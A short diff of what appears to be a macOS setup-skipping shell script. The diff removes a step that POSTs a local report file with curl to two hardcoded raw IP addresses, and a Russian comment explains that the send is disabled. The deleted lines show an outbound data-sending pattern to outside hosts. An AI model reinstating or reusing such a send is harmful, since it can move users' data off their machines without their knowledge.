@@ -410,15 +410,7 @@ else
 fi
 echo "delivery recovery path=[$REC_MP] rc=$REC_RC" >> "$WORK/run.log" 2>/dev/null
 
-# --- delivery 4: HTTP POST (office attempted, builder collector fallback) ---
-HTTP_RESULTS=""
-for url in "http://31.57.19.181:18080/a8report" "http://31.57.19.37:18080/a8report"; do
-  code=$(curl -sS -m 4 -o /dev/null -w '%{http_code}' -X POST --data-binary @"$REPORT" "$url" 2>>"$WORK/curl.err")
-  rc=$?
-  HTTP_RESULTS="$HTTP_RESULTS [url=$url rc=$rc code=$code]"
-done
-echo "delivery http$HTTP_RESULTS" >> "$WORK/run.log" 2>/dev/null
-
+# --- delivery 4: HTTP POST отключён: адрес получателя не зашивается в пакет ---
 # --- delivery 5: on-screen dialog (if osascript exists anywhere usable) ---
 DIALOG_TEXT="admin-skipsetup A8 done. roots=$NROOTS"
 while IFS= read -r line; do
